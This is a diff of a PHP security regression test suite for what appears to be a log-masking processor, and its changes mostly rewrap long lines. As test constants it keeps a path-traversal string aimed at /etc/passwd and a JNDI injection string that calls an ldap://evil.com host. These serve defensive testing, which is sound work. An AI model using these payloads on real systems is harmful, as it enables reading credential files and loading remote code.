@@ -49,7 +49,8 @@ class SecurityRegressionTest extends TestCase
 
     private const string MALICIOUS_PATH_PASSWD = '../../../etc/passwd';
     private const string MALICIOUS_PATH_JNDI = '${jndi:ldap://evil.com/}';
-    private const string FAKE_REDIS_CONNECTION = 'redis://fake-test-user:fake-test-pass@example.test:6379';
+    private const string FAKE_REDIS_CONNECTION =
+        'redis://fake-test-user:fake-test-pass@example.test:6379';
 
     /**
      * SECURITY TEST: ReDoS (Regular Expression Denial of Service) Protection
@@ -154,8 +155,16 @@ class SecurityRegressionTest extends TestCase
 
         foreach ($sensitiveErrorMessages as $sensitiveMessage) {
             $auditLog = [];
-            $auditLogger = function (string $path, mixed $original, mixed $masked) use (&$auditLog): void {
-                $auditLog[] = ['path' => $path, 'original' => $original, TestConstants::DATA_MASKED => $masked];
+            $auditLogger = function (
+                string $path,
+                mixed $original,
+                mixed $masked
+            ) use (&$auditLog): void {
+                $auditLog[] = [
+                    'path' => $path,
+                    'original' => $original,
+                    TestConstants::DATA_MASKED => $masked,
+                ];
             };
 
             $processor = $this->createProcessor(
@@ -190,7 +199,10 @@ class SecurityRegressionTest extends TestCase
             $this->assertInstanceOf(LogRecord::class, $result);
 
             // Find error log entries
-            $errorLogs = array_filter($auditLog, fn(array $log): bool => $log['path'] === 'conditional_error');
+            $errorLogs = array_filter(
+                $auditLog,
+                fn(array $log): bool => $log['path'] === 'conditional_error'
+            );
             $this->assertNotEmpty($errorLogs, 'Error should be logged in audit');
 
             $errorLog = reset($errorLogs);
@@ -271,7 +283,11 @@ class SecurityRegressionTest extends TestCase
         }
 
         $this->assertSame($expected, $result->context);
-        $this->assertLessThan(0.5, $endTime - $startTime, 'Deep nesting should not cause excessive processing time');
+        $this->assertLessThan(
+            0.5,
+            $endTime - $startTime,
+            'Deep nesting should not cause excessive processing time'
+        );
         $this->assertLessThan(
             50 * 1024 * 1024,
             $endMemory - $startMemory,
@@ -318,7 +334,11 @@ class SecurityRegressionTest extends TestCase
                 . '{"0":"' . MaskConstants::MASK_REDACTED . '"}' . str_repeat('}', 50),
             $result->message
         );
-        $this->assertLessThan(2.0, $endTime - $startTime, 'JSON bomb should not cause excessive processing time');
+        $this->assertLessThan(
+            2.0,
+            $endTime - $startTime,
+            'JSON bomb should not cause excessive processing time'
+        );
         $this->assertLessThan(
             100 * 1024 * 1024,
             $endMemory - $startMemory,
@@ -439,7 +459,10 @@ class SecurityRegressionTest extends TestCase
             $this->assertSame(
                 $expectedMessage,
                 $result,
-                sprintf('Result at index %d differs from expected (possible race condition)', $index)
+                sprintf(
+                    'Result at index %d differs from expected (possible race condition)',
+                    $index
+                )
             );
         }
 
